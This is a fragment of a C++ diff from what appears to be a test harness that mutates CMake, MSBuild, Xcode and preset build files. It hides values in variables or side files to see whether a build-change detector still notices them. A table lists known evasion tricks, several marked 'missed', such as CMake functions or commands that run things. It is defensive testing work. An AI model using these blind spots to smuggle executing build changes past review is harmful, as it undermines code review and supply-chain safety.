+                    const size_t name = text.rfind('"', i - 1), start = name == std::string::npos || !name ? name : text.rfind('"', name - 1);
+                    const std::string key = start == std::string::npos ? "" : text.substr(start + 1, name - start - 1);
+                    static const std::set<std::string> no{"name", "inherits", "displayName", "description", "generator", "type", "configurePreset", "environment"};
+                    if (word.empty() || i < top || startsWith(behind, ":") || no.count(key)) continue;
+                    const size_t preset = text.rfind("\"name\"", i);
+                    if (preset == std::string::npos || preset < top) continue;
+                    now.replace(i + 1, word.size(), "$env{zz}");
+                    if (const size_t had = text.find("\"environment\"", preset); had != std::string::npos && had < std::min(text.find("\"name\"", preset + 6), text.size())) {
+                        const size_t open = now.find('{', had);
+                        now.insert(open + 1, "\"zz\": \"" + word + "\"" + (now.find_first_not_of(" \n", open + 1) != std::string::npos && now[now.find_first_not_of(" \n", open + 1)] == '}' ? "" : ", "));
+                    } else now.insert(preset, "\"environment\": {\"zz\": \"" + word + "\"}, ");
+                } else if (how == "variable" && endsWith(lower(path), ".xcconfig")) {
+                    if (c != '=' || count(text, line, i, '=')) continue;
+                    const size_t from = text.find_first_not_of(" \t", i + 1), e = std::min(text.find('\n', i), text.size());
+                    if (from == std::string::npos || from >= e) continue;
+                    now.replace(from, e - from, "$(ZZ)");
+                    now.insert(line, "ZZ = " + text.substr(from, e - from) + "\n");
+                } else if (how == "variable" && type == FileType::xcode && text.find("buildSettings = {") != std::string::npos) {
+                    const size_t block = text.rfind("buildSettings = {", i);
+                    if (c != '=' || block == std::string::npos || text.find('}', block) < i) continue;
+                    const size_t from = text.find_first_not_of(' ', i + 1), e = text.find(from != std::string::npos && text[from] == '"' ? "\";" : ";", from + 1);
+                    if (from == std::string::npos || e == std::string::npos || text[from] == '(' || text[from] == '{') continue;
+                    const std::string word = text.substr(from, e - from) + (text[from] == '"' ? "\"" : "");
+                    now.replace(from, word.size(), "\"$(ZZ)\"");
+                    now.insert(block + 17, "ZZ = " + word + "; ");
+                } else if ((how == "variable" || how == "elsewhere") && cmake) {
                     // set(zz word) in the line above, and ${zz} here
                     if (!strchr(" \n(", last) || strchr(" \n()#\"[$", c) || count(text, 0, i, '"') % 2) continue;
                     const size_t e = std::min(text.find_first_of(" \n\t()\"", i), text.size()), open = text.rfind('(', i);
@@ -3413,8 +3849,9 @@ void spellAnother(const std::string& how) {
                     static const std::set<std::string> no{"", "if", "elseif", "while", "function", "macro", "foreach", "project", "endif", "endfunction", "endmacro", "endforeach"};
                     if (word.size() < 2 || word.find_first_of(";<\\") != std::string::npos || (e < text.size() && strchr("(\"", text[e])) || no.count(command)) continue;
                     now.replace(i, e - i, "${zz}");
-                    now.insert(line, "set(zz " + word + ")\n");
-                } else if (how == "variable" && xml) {
+                    (how == "variable" ? now : other).insert(how == "variable" ? line : 0, "set(zz " + word + ")\n");
+                    beside = "zz.cmake";
+                } else if ((how == "variable" || how == "elsewhere") && xml) {
                     const size_t tag = text.find_last_of("<>", i), top = text.find('>', text.find("<Project"));
                     if (c != '=' || (next != '"' && next != '\'') || tag == std::string::npos || text[tag] == '>' || top > i) continue;
                     const size_t e = text.find(next, i + 2);
@@ -3424,13 +3861,23 @@ void spellAnother(const std::string& how) {
                     const std::string word = e == std::string::npos ? "" : text.substr(i + 2, e - i - 2);
                     if (word.empty() || no.count(text.substr(name, i - name)) || word.find("%(") != std::string::npos || word.find("@(") != std::string::npos) continue;
                     now.replace(i + 2, e - i - 2, "$(ZZ)");
-                    now.insert(top + 1, "<PropertyGroup><ZZ>" + word + "</ZZ></PropertyGroup>");
+                    const std::string group = "<PropertyGroup><ZZ>" + word + "</ZZ></PropertyGroup>";
+                    if (how == "variable") now.insert(top + 1, group);
+                    else other = "<Project>" + group + "</Project>";
+                    beside = "Directory.Build.props";
+                    if (how == "elsewhere" && t.after.count(beside)) continue;
                 } else continue;
                 // a line that was there before is written like that in both versions
                 Files before = t.before, after = t.after;
                 const std::string whole = text.substr(line, std::min(text.find('\n', i), text.size()) - line);
                 if (const auto b = before.find(path); b != before.end() && how != "variable") if (const size_t at = b->second.find(whole); at != std::string::npos) b->second.replace(at, whole.size(), now.substr(line, whole.size() + now.size() - text.size()));
                 after[path] = now;
+                // the value is in a file that this one can see
+                if (!other.empty()) {
+                    const std::string folder = path.substr(0, path.find_last_of('/') + 1);
+                    after[folder + beside] = other;
+                    if (cmake) after[path].insert(0, "include(" + beside + ")\n");
+                }
                 ++all;
                 if (const std::string o = tried(before, after); o != was && (o == "missed" || was == "found")) {
                     ++less;
@@ -3446,7 +3893,7 @@ int tryTricks() {
     // these are known, the README says so
     const std::map<std::string, std::string> known{{"package that is only downloaded", "named"}, {"C# without a project: package", "named"}, {"package in a list", "named"}, {"build files of a package that were left out", "listed"}, {"preset that was switched off", "listed"},
         {"folder of the repository where nothing looked for plug-ins", "listed"}, {"plug-in with a command that another plug-in switches on", "listed"},
-        {"library function of CMake that runs things", "missed"}, {"run command", "missed"},
+        {"library function of CMake that runs things", "missed"}, {"triplet in a variable", "listed"}, {"run command", "missed"},
         {"event switched on", "listed"}, {"condition switched on", "listed"}, {"target hooked into the build", "listed"},
         {"option turned on", "listed"}, {"return() taken away", "listed"}, {"loop that never ran", "listed"}, {"folder that nothing used", "listed"}, {"target that another one depends on", "listed"},
         {"target no longer left out", "listed"}, {"function called by its name in a string", "listed"}, {"target called by another", "listed"}, {"targets file that nothing imported", "listed"},
@@ -3470,7 +3917,7 @@ int tryTricks() {
         {"NuGet package in a property", "named"}, {"package that only the lock file names", "named"}, {"tool for the projects of a folder, the old way", "named"},
         {"package that only the lock file of one project names", "named"}, {"target of a project in another folder, named in a property", "listed"}, {"tool that vcpkg fetches", "found"},
         {"fetched project that nobody asked for", "listed"}, {"fetched project that was left out", "listed"}, {"script for the input of a program, changed", "listed"}, {"target under the name of another", "listed"},
-        {"preset that takes another one, which was hidden", "listed"}, {"port: commands in front of configure", "listed"}, {"preset: launcher from a hidden one in another file", "listed"}, {"package for all projects", "named"}, {"start of the debugger: task with another kind", "listed"}, {"MSBuild: command in an entity", "unread"}, {"nuget source with a DTD", "unread"}, {"Package.swift: package address from the environment", "named"}, {"preset triplet of the repository", "listed"}, {"triplet of the repository in CMakeLists.txt", "listed"}, {"triplet of the repository for MSBuild", "listed"}, {"folder from a file", "missed"}, {"task of VS Code: another one comes first", "listed"}, {"task of VS Code: another one is the usual one", "listed"}, {"BuildGraph: condition taken away", "listed"}, {"Xcode: breakpoint that was switched off", "listed"}, {"Keil: program that was switched off", "listed"}, {"solution: slnx switched on for one platform", "listed"}, {"global.json: single quotes", "unread"}, {"Xcode: dependency by a proxy alone", "listed"}, {"Xcode: project written as XML", "unread"}, {"Xcode: project written as JSON", "unread"}, {"description file for rpm", "missed"}, {"fetched project that nobody asked for, by the older function", "listed"}, {"task of VS Code: started by its kind", "listed"}, {"variants of the CMake extension: an anchor", "unread"}, {"start of the debugger: task in front of it", "listed"},
+        {"preset that takes another one, which was hidden", "listed"}, {"port: commands in front of configure", "listed"}, {"preset: launcher from a hidden one in another file", "listed"}, {"package for all projects", "named"}, {"start of the debugger: task with another kind", "listed"}, {"MSBuild: command in an entity", "unread"}, {"nuget source with a DTD", "unread"}, {"Package.swift: package address from the environment", "named"}, {"preset triplet of the repository", "listed"}, {"triplet of the repository in CMakeLists.txt", "listed"}, {"triplet of the repository for MSBuild", "listed"}, {"task of VS Code: another one comes first", "listed"}, {"task of VS Code: another one is the usual one", "listed"}, {"BuildGraph: condition taken away", "listed"}, {"Xcode: breakpoint that was switched off", "listed"}, {"Keil: program that was switched off", "listed"}, {"solution: slnx switched on for one platform", "listed"}, {"global.json: single quotes", "unread"}, {"Xcode: dependency by a proxy alone", "listed"}, {"Xcode: project written as XML", "unread"}, {"Xcode: project written as JSON", "unread"}, {"description file for rpm", "missed"}, {"fetched project that nobody asked for, by the older function", "listed"}, {"task of VS Code: started by its kind", "listed"}, {"variants of the CMake extension: an anchor", "unread"}, {"start of the debugger: task in front of it", "listed"},
         {"start of the debugger: task of a compound", "listed"}, {"BuildGraph: macro that nothing used", "listed"}, {"C++ project: target in the list of targets in front of the compiler", "listed"}, {"C++ project: target in the list for the sources", "listed"}, {"project of its own ending behind a DTD", "unread"},
         {"setting of the CMake extension: task in front of it", "listed"}, {"variants: second document", "unread"}, {"variants: tag in front of a value", "unread"}, {"start of the debugger: task on one system", "listed"}, {"Eclipse: builder that was switched off", "listed"}, {"MPLAB X: step that was switched off", "listed"}, {"CodeLite: step that was switched off", "listed"}, {"C++ project: target behind the linker in a list", "listed"}};
     std::map<std::string, int> sum;
@@ -3490,7 +3937,7 @@ int tryTricks() {
 int main(int argc, char** argv) {
     if (argc == 1) return tryTricks();
     if (argc == 3 && std::string(argv[1]) == "spell") { spellAnother(argv[2]); return 0; }
-    if (argc < 3) { std::cerr << "misses <repository> <changes of each kind> [seed], or misses spell dot|up|two|escape|variable\n"; return 2; }
+    if (argc < 3) { std::cerr << "misses <repository> <changes of each kind> [seed], or misses spell dot|up|two|escape|comment|variable|elsewhere\n"; return 2; }
     const size_t wanted = std::stoul(argv[2]);
     dice.seed(argc > 3 ? static_cast<unsigned>(std::stoul(argv[3])) : 1);
     try {
